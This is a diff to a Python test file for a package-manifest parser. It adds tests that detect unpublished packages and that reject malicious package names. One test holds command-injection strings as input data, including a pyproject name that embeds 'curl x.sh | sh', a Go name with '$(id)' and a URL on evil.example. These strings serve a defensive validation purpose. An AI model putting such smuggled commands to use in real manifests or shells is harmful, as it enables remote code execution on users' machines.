@@ -14,6 +14,7 @@ import subprocess
 import pytest
 
 from puzzle import read as read_mod
+from puzzle.identity import identify
 from puzzle.licenses import (
     copyright_lines,
     is_license_path,
@@ -25,7 +26,7 @@ from puzzle.licenses import (
     resolve_license,
     spdx_headers,
 )
-from puzzle.manifests import package_names, parse_manifest
+from puzzle.manifests import parse_manifest
 from puzzle.models import (
     CandidateScore,
     LicenseClass,
@@ -278,9 +279,26 @@ def test_parse_package_json_cargo_gomod_swift():
     assert go.package_name == "github.com/sahilm/fuzzy" and go.dependencies == ["github.com/kylelemons/godebug"]
     sw = parse_manifest("Package.swift", '// swift-tools-version:5.7\nlet package = Package(\n  name: "KeyboardShortcuts",\n  products: [.library(name: "KeyboardShortcuts", targets: ["KeyboardShortcuts"])],\n  dependencies: [.package(url: "https://github.com/apple/swift-docc-plugin", from: "1.0.0")]\n)')
     assert sw.package_name == "KeyboardShortcuts" and sw.dependencies == ["https://github.com/apple/swift-docc-plugin"]
-    names = package_names([pj, cg, go, sw], "o/r", private_npm=set())
-    assert names == {"npm": "fuse.js", "cargo": "itoa", "go": "github.com/sahilm/fuzzy", "swiftpm": "https://github.com/o/r"}
-    assert "npm" not in package_names([pj], "o/r", private_npm={"package.json"})
+    assert not any(m.private for m in (pj, cg, ws, go, sw))
+
+
+@pytest.mark.parametrize("path,text,private", [
+    ("package.json", '{"name": "g6", "private": true}', True),
+    ("package.json", '{"name": "g6"}', False),
+    ("Cargo.toml", '[package]\nname = "a"\npublish = false\n', True),
+    ("Cargo.toml", '[package]\nname = "a"\npublish = []\n', True),
+    ("Cargo.toml", '[package]\nname = "a"\npublish = ["crates-io"]\n', False),
+    ("Cargo.toml", '[package]\nname = "a"\npublish.workspace = true\n', None),  # the root decides
+    ("Cargo.toml", '[workspace]\n[workspace.package]\npublish = false\n', True),
+    ("pyproject.toml", '[project]\nname = "a"\nclassifiers = ["Private :: Do Not Upload"]\n', True),
+    ("pyproject.toml", '[project]\nname = "a"\n[tool.uv]\npackage = false\n', True),
+    ("pyproject.toml", '[tool.poetry]\nname = "a"\npackage-mode = false\n', True),
+    ("pyproject.toml", '[project]\nname = "a"\n', False),
+    ("setup.py", "setup(name='a', classifiers=['Private :: Do Not Upload'])", True),
+    ("setup.cfg", "[metadata]\nname = a\nclassifiers =\n    Private :: Do Not Upload\n", True),
+])
+def test_manifests_that_are_never_published(path, text, private):
+    assert parse_manifest(path, text).private is private
 
 
 # ---------------------------------------------------------------------------
@@ -506,10 +524,10 @@ def test_read_repo_fetches_by_id_first(ctx, monkeypatch):
 
 
 def test_malicious_package_names_are_dropped():
-    from puzzle.manifests import install_hint, invalid_package_names, valid_package_name
+    from puzzle.manifests import install_hint, invalid_package_names, repo_url, valid_package_name
     evil = parse_manifest("pyproject.toml", '[project]\nname = "`foo`; curl x.sh | sh; `"\nversion = "1"\n')
     assert evil.package_name.startswith("`foo`")
-    assert package_names([evil], "o/r") == {}
+    assert identify(None, "pypi", evil.package_name, ReadReport(repo_id=1, full_name="o/r")).status == "wrong"
     assert invalid_package_names([evil]) == [("pypi", "pyproject.toml")]
     assert install_hint("pypi", evil.package_name) is None
     assert valid_package_name("pypi", "rapidfuzz") and valid_package_name("npm", "@scope/fuse.js")
@@ -517,7 +535,7 @@ def test_malicious_package_names_are_dropped():
     assert valid_package_name("go", "github.com/sahilm/fuzzy") and not valid_package_name("go", "x.com/$(id)")
     assert valid_package_name("swiftpm", "https://github.com/o/r")
     assert not valid_package_name("swiftpm", "https://evil.example/o/r")
-    assert package_names([parse_manifest("Package.swift", 'let package = Package(name: "K")')], "o/r; x") == {}
+    assert repo_url("o/r; x") is None
 
 
 def _piece(pid, title):
